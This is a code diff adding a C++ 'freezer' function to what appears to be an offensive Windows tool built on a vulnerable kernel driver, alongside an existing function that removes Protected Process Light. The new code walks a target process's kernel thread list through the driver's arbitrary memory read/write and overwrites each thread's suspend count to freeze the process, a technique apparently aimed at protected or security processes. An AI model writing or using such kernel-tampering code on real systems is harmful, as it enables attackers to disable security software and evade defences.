@@ -148,3 +148,36 @@ void removeppl(VulnerableDriver& driver, UINT64 pid, const kerneloffsets& offset
     printf("done\n");
 
 }
+
+void freezer(VulnerableDriver& driver, UINT64 pid, bool freeze, const kerneloffsets& offsets) {
+    UINT64 target = getprocessbypid(driver, pid, offsets);
+
+    UINT64 head = target + offsets.EP_ThreadListHead;  //ep thread list head
+
+    UINT64 currentflink;
+    
+    driver.Read(&currentflink, head, 0x8);
+
+    while (currentflink != head && currentflink != 0) {
+
+
+     UINT64 ethread = currentflink - offsets.ET_ThreadListEntry; //get base of curent thread ep/kthread same thing. 
+
+     UINT64 block = 0;
+     driver.Read(&block, ethread + offsets.KT_SuspendCount, 0x8); //location of suspend area 
+     if (freeze) {
+         block = (block & 0xFFFFFFFFFFFFFF00) | 0x01;
+     }
+     else {
+         block = (block & 0xFFFFFFFFFFFFFF00) | 0x00;
+     }
+
+     printf("suspended current amount: %016llx\n", block);
+     driver.Write(ethread + offsets.KT_SuspendCount, block);
+
+            
+     driver.Read(&currentflink, currentflink, 0x8); //flink of thread 
+    }
+    
+
+}
